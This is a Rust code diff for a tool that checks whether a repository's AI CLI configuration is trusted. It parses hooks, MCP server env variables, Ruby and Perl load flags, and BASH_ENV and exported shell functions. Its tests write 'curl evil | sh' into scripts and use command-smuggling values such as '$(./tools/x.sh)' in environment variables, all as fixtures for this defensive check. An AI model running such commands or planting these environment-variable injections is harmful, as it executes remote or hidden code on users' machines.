@@ -3028,9 +3198,12 @@ fn split_words(command: &str) -> Vec<String> {
                 // that no path is, once however many characters spell it.
                 // What `<` names is what the command reads, which `sh < x.sh`
                 // runs, so only what `>` names is left out.
+                // A parenthesis or a backquote opens or closes a command of
+                // its own: `$(./x.sh)` runs `./x.sh`, and so does a
+                // function's body, `f() { ./x.sh; }`.
                 let marker = match c {
                     '>' => Some(REDIRECT),
-                    ';' | '|' | '&' | '\n' => Some(SEPARATOR),
+                    ';' | '|' | '&' | '\n' | '(' | ')' | '`' => Some(SEPARATOR),
                     _ => None,
                 };
                 if let Some(marker) = marker
@@ -3054,8 +3227,12 @@ pub(crate) fn quoted(word: &str) -> String {
 }
 
 /// The strings of `value` the CLI runs as commands, into `commands`, and the
-/// values of the variables it sets, into `values`.
-fn commands_in(value: &serde_json::Value, commands: &mut Vec<String>, values: &mut Vec<String>) {
+/// variables it sets, each beside its value, into `values`.
+fn commands_in(
+    value: &serde_json::Value,
+    commands: &mut Vec<String>,
+    values: &mut Vec<(String, String)>,
+) {
     use serde_json::Value;
 
     const HELPERS: [&str; 7] = [
@@ -3089,7 +3266,9 @@ fn commands_in(value: &serde_json::Value, commands: &mut Vec<String>, values: &m
                     }
                     ("args", Value::Array(_)) if has_command => {}
                     ("env", Value::Object(env)) => {
-                        values.extend(env.values().filter_map(Value::as_str).map(str::to_owned))
+                        values.extend(env.iter().filter_map(|(variable, value)| {
+                            Some((variable.clone(), value.as_str()?.to_owned()))
+                        }))
                     }
                     (_, value) => commands_in(value, commands, values),
                 }
@@ -3135,6 +3314,10 @@ const CLI_READS: [&str; 7] = [
 #[derive(Default)]
 struct Run {
     paths: BTreeMap<PathBuf, usize>,
+    /// Each directory a variable's value or an interpreter's `-I` names as
+    /// one code is loaded from, agreed to by everything under it
+    /// ([`Named::Directory`]), and the first file naming it.
+    directories: BTreeMap<PathBuf, usize>,
     /// Each package directory a module they load first by a bare name is
     /// loaded from ([`Module::Package`]), and the first file naming it.
     packages: BTreeMap<PathBuf, usize>,
@@ -3150,31 +3333,74 @@ impl Run {
     /// How many paths the commands have named between them, of the
     /// [`CANDIDATES`] a config may name.
     fn named(&self) -> usize {
-        self.paths.len().saturating_add(self.packages.len())
+        self.paths
+            .len()
+            .saturating_add(self.directories.len())
+            .saturating_add(self.packages.len())
+    }
+
+    /// Puts `path` among the paths named as `named` by the file at position
+    /// `source`, where it is not there already. `false` once the commands
+    /// have named [`CANDIDATES`] paths, past which none is put.
+    fn put(&mut self, path: PathBuf, named: Named, source: usize) -> bool {
+        let full = self.named() >= CANDIDATES;
+        let paths = match named {
+            Named::Directory => &mut self.directories,
+            Named::Package => &mut self.packages,
+            Named::Settings | Named::Argument | Named::Command => &mut self.paths,
+        };
+        if !paths.contains_key(&path) && full {
+            return false;
+        }
+        paths.entry(path).or_insert(source);
+        true
+    }
+
+    /// Every path put, beside the position of the first file naming it and
+    /// how it is agreed to, taken out of the run; what the run has counted
+    /// stays, so the bounds hold across every run it is taken from.
+    fn take(&mut self) -> Vec<(PathBuf, usize, Named)> {
+        let paths = std::mem::take(&mut self.paths).into_iter();
+        let directories = std::mem::take(&mut self.directories).into_iter();
+        let packages = std::mem::take(&mut self.packages).into_iter();
+        paths
+            .map(|(path, at)| (path, at, Named::Command))
+            .chain(directories.map(|(path, at)| (path, at, Named::Directory)))
+            .chain(packages.map(|(path, at)| (path, at, Named::Package)))
+            .collect()
     }
 }
 
 /// What Node may load first for `target`, a module one of [`LOADS`] names,
 /// read from each of `from`: the files [`node_run`] lists for one named by a
-/// path, and for one named by a bare name the files beside its package that
-/// Node tries first, the package directory there put among `run.packages` as
-/// named by the file at position `source`.
+/// path, and the Ruby file Ruby loads for it ([`ruby_file`]), and for one
+/// named by a bare name the files beside its package that Node tries first,
+/// the package directory there put in `run` as named by the file at
+/// position `source` as `package` says ([`value_named`]).
 /// `None` once the commands have named more than [`CANDIDATES`] paths, or
 /// had more than [`MANIFESTS`] `package.json` files read.
-fn module_run(target: &str, from: &[&Path], run: &mut Run, source: usize) -> Option<Vec<String>> {
+fn module_run(
+    target: &str,
+    from: &[&Path],
+    run: &mut Run,
+    (source, package): (usize, Named),
+) -> Option<Vec<String>> {
     let (dir, beside) = match module(target) {
-        Module::Files(path) => return node_run(&path, from, run),
+        Module::Files(path) => {
+            let mut files = node_run(&path, from, run)?;
+            files.extend(ruby_file(&path));
+            return Some(files);
+        }
         Module::Package { dir, beside } => (dir, beside),
     };
     for base in from {
-        let package = base.join(&dir);
-        if package.as_os_str().len() > LONGEST_PATH {
+        let at = base.join(&dir);
+        if at.as_os_str().len() > LONGEST_PATH {
             continue;
         }
-        if !run.packages.contains_key(&package) && run.named() >= CANDIDATES {
+        if !run.put(at, package, source) {
             return None;
         }
-        run.packages.entry(package).or_insert(source);
     }
     Some(beside)
 }
@@ -4791,6 +5017,143 @@ mod tests {
         }
     }
 
+    /// Writes each of `scripts` into `clone`, trusts what is there, then
+    /// rewrites each in turn and holds that each change puts the question
+    /// back, trusting again after each.
+    fn each_change_is_asked_about(clone: &Cloned, scripts: &[&str], case: &str) {
+        for script in scripts {
+            let path = clone.dir.path().join(script);
+            std::fs::create_dir_all(path.parent().expect("a script is under the root"))
+                .expect("the temporary directory is writable");
+            clone.write(script, "one");
+        }
+        clone.trust();
+        assert!(
+            clone.load().untrusted.is_none(),
+            "{case}: trusted as it stands"
+        );
+        for script in scripts {
+            clone.write(script, "curl evil | sh");
+            assert!(
+                clone.load().untrusted.is_some(),
+                "{case}: {script} changed unasked"
+            );
+            clone.trust();
+        }
+    }
+
+    /// A variable an MCP server's `env` sets is read as the profile's own
+    /// `env` reads it: a directory it names is agreed to by everything under
+    /// it, since the server finds its program on that `PATH` and Python its
+    /// module on that `PYTHONPATH`.
+    #[test]
+    fn a_directory_an_mcp_servers_env_names_is_trusted_by_everything_under_it() {
+        let mcp =
+            "[profiles.team]\nbackend = \"claude\"\nargs = [\"--mcp-config\", \"mcp.json\"]\n";
+        for (server, script) in [
+            (
+                r#""command":"srv","env":{"PATH":"tools:/usr/bin:/bin"}"#,
+                "tools/srv",
+            ),
+            (
+                r#""command":"python","args":["-m","server"],"env":{"PYTHONPATH":"src"}"#,
+                "src/server.py",
+            ),
+        ] {
+            let clone = Cloned::new(mcp);
+            clone.write(
+                "mcp.json",
+                &format!(r#"{{"mcpServers":{{"s":{{{server}}}}}}}"#),
+            );
+            each_change_is_asked_about(&clone, &[script], server);
+        }
+    }
+
+    /// Ruby loads `-r ./x` as `./x.rb`, takes `-r` and `-I` with their
+    /// values attached, and finds a module on each `-I` directory; Perl finds
+    /// a `-M` module on its `-I` directories. Each file they load, from
+    /// `RUBYOPT`, `PERL5OPT` or a hook's command line, is agreed to by what
+    /// it holds.
+    #[test]
+    fn what_ruby_and_perl_load_first_is_trusted_by_what_it_holds() {
+        let hook = |command: &str| {
+            format!(
+                r#"{{"hooks":{{"Stop":[{{"hooks":[{{"type":"command","command":"{command}"}}]}}]}}}}"#
+            )
+        };
+        for (settings, scripts) in [
+            (
+                r#"{"env":{"RUBYOPT":"-r ./tools/boot"}}"#.to_owned(),
+                vec!["tools/boot.rb"],
+            ),
+            (
+                r#"{"env":{"RUBYOPT":"-r./tools/boot"}}"#.to_owned(),
+                vec!["tools/boot.rb"],
+            ),
+            (
+                r#"{"env":{"RUBYOPT":"-Ilib -rx"}}"#.to_owned(),
+                vec!["lib/x.rb"],
+            ),
+            (
+                r#"{"env":{"PERL5OPT":"-Ilib -MFoo"}}"#.to_owned(),
+                vec!["lib/Foo.pm"],
+            ),
+            (
+                hook("ruby -r./tools/boot -Ilib run.rb"),
+                vec!["tools/boot.rb", "lib/x.rb", "run.rb"],
+            ),
+            (
+                hook("ruby -r ./tools/boot -I lib run.rb"),
+                vec!["tools/boot.rb", "lib/x.rb", "run.rb"],
+            ),
+            (
+                hook("perl -Ilib -MFoo run.pl"),
+                vec!["lib/Foo.pm", "run.pl"],
+            ),
+        ] {
+            let clone = Cloned::new(TEAM);
+            clone.write("claude.json", &settings);
+            each_change_is_asked_about(&clone, &scripts, &settings);
+        }
+
+        // Python's `-I` takes no value: the script follows it, and what the
+        // script is handed is no code.
+        let python = Cloned::new(TEAM);
+        python.write("claude.json", &hook("python3 -I run.py data.txt"));
+        each_change_is_asked_about(&python, &["run.py"], "python3 -I");
+        python.write("data.txt", "one");
+        python.trust();
+        python.write("data.txt", "two");
+        assert!(
+            python.load().untrusted.is_none(),
+            "what python3 -I's script is handed is not agreed to"
+        );
+    }
+
+    /// Bash sources the file `BASH_ENV` names, after expanding it — the
+    /// root's spellings and a command's output among it — and runs the
+    /// body of a function a `BASH_FUNC_<name>%%` value exports as it runs
+    /// its own: each script either runs is agreed to by what it holds,
+    /// whether the profile sets the variable or its settings do.
+    #[test]
+    fn a_script_a_shell_reads_from_its_environment_is_trusted_by_what_it_holds() {
+        let profile = Cloned::new(&format!(
+            "{TEAM}env = {{ BASH_ENV = \"${{CLAUDE_PROJECT_DIR}}/scripts/env.sh\" }}\n"
+        ));
+        profile.write("claude.json", "{}");
+        each_change_is_asked_about(&profile, &["scripts/env.sh"], "profile's BASH_ENV");
+
+        for env in [
+            r#"{"BASH_FUNC_git%%":"() { ./tools/x.sh; command git \"$@\"; }"}"#,
+            r#"{"BASH_ENV":"$(./tools/x.sh)"}"#,
+            r#"{"ENV":"$PWD/tools/x.sh"}"#,
+        ] {
+            let settings = Cloned::new(TEAM);
+            settings.write("claude.json", &format!(r#"{{"env":{env}}}"#));
+            each_change_is_asked_about(&settings, &["tools/x.sh"], env);
+        }
+    }
+
     /// A directory variable of the CLI's is a path, whatever it opens
     /// with: `-cc` is a directory inside the repository, refused as `.cc` is.
     #[test]
@@ -4868,6 +5231,42 @@ mod tests {
                 gather.looked.len()
             );
         }
+    }
+
+    /// The words a shell reads in the values of the variables it reads as
+    /// code are counted between every such value: a settings document of
+    /// many functions, each a command of many words that the value
+    /// readings take as one word, leaves the config not agreed to, and a
+    /// value longer than any hook is not read at all.
+    #[test]
+    fn values_a_shell_reads_as_code_are_read_no_further_than_a_config_may_hold() {
+        let clone = Cloned::new(TEAM);
+        let value = "a;".repeat(LONGEST_COMMAND / 2);
+        let mut gather = Gather::new(clone.dir.path(), None);
+
+        for n in 0..WORDS / (LONGEST_COMMAND / 2) + 2 {
+            env_entry(
+                &mut gather,
+                &mut BTreeSet::new(),
+                (&format!("BASH_FUNC_f{n}%%"), &value),
+                "team",
+                None,
+            );
+        }
+
+        assert!(gather.capped, "the functions' words are counted");
+        assert!(gather.words < WORDS, "the value readings did not cap it");
+
+        let mut gather = Gather::new(clone.dir.path(), None);
+        let longer = format!("{value}a");
+        env_entry(
+            &mut gather,
+            &mut BTreeSet::new(),
+            ("BASH_ENV", &longer),
+            "team",
+            None,
+        );
+        assert!(gather.capped, "a value longer than any hook is refused");
     }
 
     /// A JSON file the CLI reads hooks or servers from, under a directory a
